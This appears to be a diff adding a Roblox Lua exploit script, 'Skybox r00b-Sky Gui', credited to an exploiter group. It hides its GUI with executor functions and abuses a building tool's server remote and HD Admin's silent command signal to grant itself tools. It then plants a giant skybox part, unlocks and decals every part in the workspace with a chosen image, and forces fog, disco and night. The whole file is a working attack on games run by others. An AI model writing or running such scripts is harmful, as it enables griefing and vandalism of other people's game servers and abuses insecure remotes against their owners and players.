@@ -1,0 +1,198 @@
+local Players = game:GetService("Players")
+local CoreGui = game:GetService("CoreGui")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local UserInputService = game:GetService("UserInputService")
+
+local player = Players.LocalPlayer or Players.PlayerAdded:Wait()
+
+if player.PlayerGui:FindFirstChild("R00bSkyGui") then
+	player.PlayerGui.R00bSkyGui:Destroy()
+end
+if CoreGui:FindFirstChild("R00bSkyGui") then
+	CoreGui.R00bSkyGui:Destroy()
+end
+
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "R00bSkyGui"
+ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+ScreenGui.ResetOnSpawn = false
+
+pcall(function()
+	if syn and syn.protect_gui then
+		syn.protect_gui(ScreenGui)
+		ScreenGui.Parent = CoreGui
+	elseif gethui then
+		ScreenGui.Parent = gethui()
+	else
+		ScreenGui.Parent = CoreGui
+	end
+end)
+
+if not ScreenGui.Parent then
+	ScreenGui.Parent = player:WaitForChild("PlayerGui")
+end
+
+local function styleButton(btn)
+	btn.TextColor3 = Color3.fromRGB(0, 170, 255)
+	btn.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	btn.BackgroundTransparency = 0
+	btn.BorderColor3 = Color3.fromRGB(0, 170, 255)
+	btn.TextSize = 13
+	btn.FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)
+end
+
+local function getSyncAPI()
+	if player and player.Character then
+		for _, v in ipairs(player.Character:GetDescendants()) do
+			if v.Name == "SyncAPI" then return v end
+		end
+	end
+	for _, v in ipairs(player:GetDescendants()) do
+		if v.Name == "SyncAPI" then return v end
+	end
+	for _, v in ipairs(ReplicatedStorage:GetDescendants()) do
+		if v.Name == "SyncAPI" then return v end
+	end
+	return nil
+end
+
+local Frame = Instance.new("Frame", ScreenGui)
+Frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+Frame.BackgroundTransparency = 0
+Frame.Size = UDim2.new(0, 350, 0, 250)
+Frame.Position = UDim2.new(0.5, -175, 0.5, -125)
+Frame.BorderColor3 = Color3.fromRGB(0, 170, 255)
+Frame.Visible = true
+
+local dragging, dragStart, startPos
+Frame.InputBegan:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+		dragging = true
+		dragStart = input.Position
+		startPos = Frame.Position
+
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+			end
+		end)
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+		local delta = input.Position - dragStart
+		Frame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+	end
+end)
+
+local TitleLabel = Instance.new("TextLabel", Frame)
+TitleLabel.BorderSizePixel = 0
+TitleLabel.TextSize = 15
+TitleLabel.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+TitleLabel.BackgroundTransparency = 0
+TitleLabel.TextColor3 = Color3.fromRGB(0, 170, 255)
+TitleLabel.Size = UDim2.new(1, 0, 0, 40)
+TitleLabel.Position = UDim2.new(0, 0, 0, 0)
+TitleLabel.Text = "Skybox r00b-Sky Gui"
+TitleLabel.FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)
+
+local IdTextBox = Instance.new("TextBox", Frame)
+IdTextBox.Size = UDim2.new(0, 310, 0, 45)
+IdTextBox.Position = UDim2.new(0, 20, 0, 60)
+IdTextBox.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+IdTextBox.BackgroundTransparency = 0
+IdTextBox.TextColor3 = Color3.fromRGB(0, 170, 255)
+IdTextBox.BorderColor3 = Color3.fromRGB(0, 170, 255)
+IdTextBox.TextSize = 13
+IdTextBox.PlaceholderText = ""
+IdTextBox.Text = ""
+IdTextBox.ClearTextOnFocus = false
+IdTextBox.FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+
+local InjectBtn = Instance.new("TextButton", Frame)
+styleButton(InjectBtn)
+InjectBtn.Size = UDim2.new(0, 310, 0, 40)
+InjectBtn.Position = UDim2.new(0, 20, 0, 120)
+InjectBtn.Text = "INJECT"
+InjectBtn.TextSize = 14
+
+local FooterLabel = Instance.new("TextLabel", Frame)
+FooterLabel.BorderSizePixel = 0
+FooterLabel.TextSize = 10
+FooterLabel.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+FooterLabel.BackgroundTransparency = 0
+FooterLabel.TextColor3 = Color3.fromRGB(0, 170, 255)
+FooterLabel.Size = UDim2.new(0, 310, 0, 30)
+FooterLabel.Position = UDim2.new(0, 20, 0, 175)
+FooterLabel.Text = "This Script by  r00bgui_Exploiters Follow account tiktok @r00bgui_real! "
+FooterLabel.FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)
+
+InjectBtn.MouseButton1Click:Connect(function()
+	local rawId = IdTextBox.Text
+	local cleanedId = rawId:gsub("rbxassetid://", ""):gsub("%s+", "")
+	
+	if cleanedId == "" then
+		return
+	end
+	
+	local assetUrl = "rbxassetid://" .. cleanedId
+	local char = player.Character or player.CharacterAdded:Wait()
+	local syncApi = getSyncAPI()
+	
+	if not syncApi then
+		return
+	end
+	
+	local req = ReplicatedStorage:FindFirstChild("HDAdminHDClient") and ReplicatedStorage.HDAdminHDClient.Signals:FindFirstChild("RequestCommandSilent")
+	
+	if req then
+		req:InvokeServer(";btools me")
+	end
+	
+	local remote = syncApi.ServerEndpoint
+	local function _(args) remote:InvokeServer(unpack(args)) end
+	
+	local root = char:WaitForChild("HumanoidRootPart")
+	local pos = root.CFrame + Vector3.new(0, 6, 0)
+	_({"CreatePart", "Normal", pos, workspace})
+	task.wait(0.2)
+	
+	local skyPart
+	for _, v in ipairs(workspace:GetChildren()) do
+		if v:IsA("BasePart") and (v.Position - pos.Position).Magnitude < 1 then
+			skyPart = v
+			break
+		end
+	end
+	
+	if skyPart then
+		_({"SetName", {[1] = skyPart}, "Sky"})
+		_({"CreateMeshes", {[1] = {["Part"] = skyPart}}})
+		_({"SyncMesh", {[1] = {["Part"] = skyPart, ["MeshId"] = "rbxassetid://111891702759441"}}})
+		_({"SyncMesh", {[1] = {["Part"] = skyPart, ["TextureId"] = assetUrl}}})
+		_({"SyncMesh", {[1] = {["Part"] = skyPart, ["Scale"] = Vector3.new(2000, 2000, 2000)}}})
+		_({"SetLocked", {[1] = skyPart}, true})
+		_({"SyncAnchor", {[1] = {["Part"] = skyPart, ["Anchored"] = true}}})
+	end
+	
+	for _, v in ipairs(workspace:GetDescendants()) do
+		if v:IsA("BasePart") then
+			task.spawn(function()
+				remote:InvokeServer("SetLocked", {[1] = v}, false)
+				for _, face in ipairs(Enum.NormalId:GetEnumItems()) do
+					remote:InvokeServer("CreateTextures", {[1] = {["Part"] = v, ["Face"] = face, ["TextureType"] = "Decal"}})
+					remote:InvokeServer("SyncTexture", {[1] = {["Part"] = v, ["Face"] = face, ["TextureType"] = "Decal", ["Texture"] = assetUrl}})
+				end
+			end)
+		end
+	end
+	
+	if req then
+		req:InvokeServer(";fog 9999999")
+		req:InvokeServer(";disco")
+		req:InvokeServer(";time 1")
+	end
+end)
+
+return ScreenGui
